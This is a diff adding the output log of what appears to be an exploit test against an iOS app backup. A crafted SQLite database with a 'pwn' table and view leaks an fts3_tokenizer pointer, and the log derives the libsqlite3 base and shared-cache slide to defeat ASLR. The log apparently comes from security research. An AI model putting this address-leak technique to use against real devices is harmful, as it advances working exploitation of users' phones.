@@ -1,0 +1,29 @@
+== backup-dir mode, compacted copy
+Manifest rows matching 'testc_leak.db': 1
+========================================================================
+domain       : AppDomain-com.example.hotd0g.KDYTF6D24S
+relativePath : Documents/testc_leak.db
+flags        : 1   fileID: abcdef0123456789   metadata_blob=1 B
+sha256       : c8506f9986a9abc6db554f2d7e3be24b6e6f3a2d55541ecd9f75c65f9adf5edb
+size         : 16384 bytes
+schema       :
+    table victim   rootpage=2    CREATE TABLE victim(x)
+    table junk     rootpage=3    CREATE TABLE junk(x)
+    table pwn      rootpage=4    CREATE TABLE pwn(v)
+    view  pwn      rootpage=0    CREATE VIEW pwn AS SELECT 1 AS z
+SELECT v FROM pwn -> ['60EC63F2C1610000', 1]
+leak hex     : 60EC63F2C1610000  (little-endian 8 bytes)
+address      : 0x000061c1f263ec60
+libsqlite3   : base = 0x61c1acc7a5a8 (addr - 0x459c46b8), slide = 0x61c00e4ea5a8
+shared cache : dsc base = 0x61c18e4ea5a8 (addr - 0x641546b8)
+VERDICT: LEAK SEEN but NOT arm64e-like (base not 16 KiB aligned or address too low).
+         This is expected for a Linux x86_64 lab output; on the iPhone the base should be 16 KiB aligned.
+========================================================================
+OVERALL: TEST C1 LEAK CONFIRMED - the compacted copy contains the fts3_tokenizer('simple') pointer.
+rc=0
+
+== backup-dir mode, uncompacted original
+rc=1
+VERDICT: ORIGINAL - file identical to testc_leak.db (not compacted).
+========================================================================
+OVERALL: leak not confirmed (see rows above).
